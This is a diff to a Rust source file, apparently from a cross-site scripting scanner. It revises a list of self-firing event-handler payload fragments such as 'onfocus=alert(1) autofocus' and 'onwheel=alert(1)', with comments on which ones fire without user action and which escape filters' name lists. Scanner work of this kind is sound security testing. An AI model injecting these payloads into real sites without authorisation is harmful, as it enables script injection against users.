@@ -6,8 +6,8 @@ use std::sync::{Mutex, OnceLock};
 
 // Context-specific payload lists
 
-/// Self-firing event-handler fragments (`handler=alert(1)` plus whatever
-/// attribute makes it fire without a user action), carried in attribute
+/// Event-handler fragments that fire by themselves (`handler=alert(1)` plus
+/// whatever attribute makes it) or on a common gesture, carried in attribute
 /// breakouts so a reflection promotes straight to `[V]` via marker DOM
 /// evidence. Shared by every quoted attribute arm of
 /// [`generate_dynamic_payloads_uncached`] and by [`generate_adaptive_payloads`]
@@ -19,11 +19,14 @@ pub(crate) const AUTOFIRING_EVENTS: &[&str] = &[
     "onfocus=alert(1) autofocus",
     "onmouseover=alert(1)",
     "onfocus=alert(1) autofocus tabindex=0",
-    "ontoggle=alert(1) popover",
+    // For a `<details>`; nothing on a page opens an injected `popover`.
+    "ontoggle=alert(1)",
     "onbeforeinput=alert(1) contenteditable",
-    "onsecuritypolicyviolation=alert(1)",
-    "onformdata=alert(1)",
-    "onslotchange=alert(1)",
+    // Every element shown gets these, and a filter's list of names often lacks
+    // them.
+    "onwheel=alert(1)",
+    "onauxclick=alert(1)",
+    "oncopy=alert(1)",
     // Modern (2025 PortSwigger cheat sheet): fires on the initial layout pass of
     // off-screen content, no interaction needed, in Chrome/Firefox/Safari. The
     // `style=content-visibility:auto` is what arms it, so it ships as one
@@ -182,9 +185,8 @@ fn generate_dynamic_payloads_uncached(context: &InjectionContext) -> Vec<String>
                     // marker. Critical for the "attribute name slot"
                     // position (`<div id='x' MARKER>`) — bare `onabort=…`
                     // never fires on a static div, but `onfocus=alert(1)
-                    // autofocus tabindex=0` and `ontoggle=alert(1) popover`
-                    // make the element auto-focusable/auto-toggled so the
-                    // reflection promotes to V instead of stalling at R.
+                    // autofocus tabindex=0` makes the element focus itself, so
+                    // the reflection promotes to V instead of stalling at R.
                     // Listed BEFORE attr_payloads so the first marker-
                     // carrying payload is also DOM-verifiable.
                     let id_marker = crate::scanning::markers::id_marker();
